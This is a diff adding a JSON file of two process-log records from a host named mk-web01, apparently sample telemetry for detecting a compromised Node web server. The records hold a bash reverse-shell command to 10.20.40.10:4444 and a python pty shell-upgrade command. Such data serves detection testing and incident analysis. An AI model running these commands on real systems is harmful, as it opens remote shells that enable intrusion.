@@ -1,0 +1,14 @@
+[
+  {
+    "host": "mk-web01",
+    "Image": "/usr/bin/bash",
+    "CommandLine": "bash -c bash -i >& /dev/tcp/10.20.40.10/4444 0>&1",
+    "ParentImage": "/usr/local/bin/node"
+  },
+  {
+    "host": "mk-web01",
+    "Image": "/usr/bin/python3",
+    "CommandLine": "python3 -c import pty;pty.spawn('/bin/bash')",
+    "ParentImage": "/usr/bin/bash"
+  }
+]
